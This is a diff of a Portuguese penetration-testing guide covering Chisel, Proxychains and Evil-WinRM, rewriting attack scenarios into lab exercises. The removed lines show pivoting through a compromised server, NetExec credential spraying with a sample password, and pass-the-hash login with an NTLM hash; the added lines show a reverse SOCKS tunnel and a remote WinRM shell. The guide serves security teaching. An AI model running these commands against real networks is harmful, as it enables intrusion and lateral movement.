@@ -81,17 +81,19 @@ chisel client [IP_atacante]:[porta_de_escuta] R:socks
 chisel client [IP_atacante]:[porta_de_escuta] [porta_local]:[IP_interno]:[porta_remota]
 ```
 
-**Exemplo Prático de Aplicação:**
+**Exemplo de uso:**
 
-- **Cenário:** Após comprometer um servidor *web* (10.0.5.10) que atua como ponte entre a DMZ e a rede interna corporativa (192.168.20.0/24), o analista precisa rotear o tráfego de ferramentas como Nmap e o próprio NetExec através dessa máquina pivô para varrer a rede interna, à qual não possui rota direta a partir de sua estação de ataque externa.
-- **Comandos Executados:**
+**Situação:** Criar, entre duas máquinas do seu laboratório, um *proxy* SOCKS5 para alcançar uma rede interna de testes.
 
 ```bash
+# Na máquina que oferece o proxy
 chisel server -p 8000 --reverse
+
+# Na máquina que está na rede interna
 chisel client 203.0.113.50:8000 R:socks
 ```
 
-- **Resultado Esperado:** Após a execução do cliente no *host* pivô, o servidor Chisel na máquina atacante abrirá localmente um *proxy* SOCKS5 (padrão: 127.0.0.1:1080). Configurando esse *proxy* no arquivo /etc/proxychains4.conf, o analista poderá rotear qualquer ferramenta de linha de comando através do túnel reverso estabelecido, alcançando efetivamente a sub-rede interna 192.168.20.0/24 como se estivesse fisicamente conectado a ela.
+**O que observar:** O servidor registra a sessão aberta e passa a oferecer um *proxy* SOCKS5 local em `127.0.0.1:1080`.
 
 ## 7.2 Proxychains — v4.17 (proxychains-ng) { #72-proxychains }
 
@@ -141,16 +143,15 @@ proxychains [comando_e_argumentos_da_ferramenta]
 proxychains nmap -sT -Pn [bloco_IP_interno_ou_CIDR]
 ```
 
-**Exemplo Prático de Aplicação:**
+**Exemplo de uso:**
 
-- **Cenário:** Com o túnel SOCKS5 reverso já estabelecido no [exemplo do Chisel](#71-chisel), o analista precisa efetivamente utilizar o NetExec para validar as credenciais de domínio previamente comprometidas contra os servidores da sub-rede interna 192.168.20.0/24, tarefa impossível sem o redirecionamento forçado do tráfego dessas ferramentas através do túnel.
-- **Comando Executado:**
+**Situação:** Com um *proxy* SOCKS5 do seu laboratório configurado em `/etc/proxychains4.conf`, verificar as portas de uma máquina de testes.
 
 ```bash
-proxychains nxc smb 192.168.20.0/24 -u joao.silva -p 'Senha@2024'
+proxychains nmap -sT -Pn 192.168.20.10
 ```
 
-- **Resultado Esperado:** O Proxychains interceptará todas as chamadas de conexão TCP realizadas pelo NetExec, redirecionando-as através do *proxy* SOCKS5 estabelecido pelo Chisel na porta 1080 local. O terminal exibirá o *log* de cada conexão sendo roteada pela cadeia (S-chain), seguido dos resultados normais do NetExec, agora referentes a *hosts* da rede interna que, sem o tunelamento, seriam completamente inacessíveis pela máquina do analista.
+**O que observar:** Cada conexão aparece em uma linha com a cadeia de *proxies* usada, seguida do resultado normal do Nmap.
 
 ## 7.3 Evil-WinRM — v3.9 { #73-evil-winrm }
 
@@ -203,14 +204,12 @@ evil-winrm -i [IP_do_alvo] -u [usuario] -p [senha] -s [diretorio_local_de_script
 menu
 ```
 
-**Exemplo Prático de Aplicação:**
+**Exemplo de uso:**
 
-- **Cenário:** Após extrair um *hash* NTLM de um administrador local através do NetExec (--sam) em um servidor Windows específico (10.0.5.40), o analista precisa estabelecer uma sessão interativa completa nesse *host* para realizar tarefas de pós-exploração mais elaboradas, como o carregamento em memória de um *script* PowerShell de enumeração adicional, sem jamais ter conhecido a senha original da conta.
-- **Comandos Executados:**
+**Situação:** Abrir um terminal remoto em uma máquina Windows do seu laboratório, com WinRM habilitado e uma conta de teste.
 
 ```bash
-evil-winrm -i 10.0.5.40 -u administrador -H aad3b435b51404eeaad3b435b51404ee:8846f7eaee8fb117ad06bdd830b7586c -s /opt/scripts_powershell
-menu
+evil-winrm -i 192.168.56.20 -u aluno -p 'SenhaDeTeste'
 ```
 
-- **Resultado Esperado:** A ferramenta autenticará com sucesso via *Pass-the-Hash*, estabelecendo um *prompt* interativo (*Evil-WinRM* PS C:\\Users\\administrador\\Documents>) equivalente a uma sessão PowerShell nativa com privilégios administrativos completos. O comando menu carregará os *scripts* PowerShell presentes no diretório local mapeado (/opt/scripts_powershell) diretamente na memória da sessão remota, disponibilizando novas funções customizadas sem deixar qualquer arquivo gravado no disco do sistema comprometido.
+**O que observar:** O *prompt* passa a mostrar `*Evil-WinRM* PS` e o diretório do usuário, indicando que os comandos são executados na máquina remota.
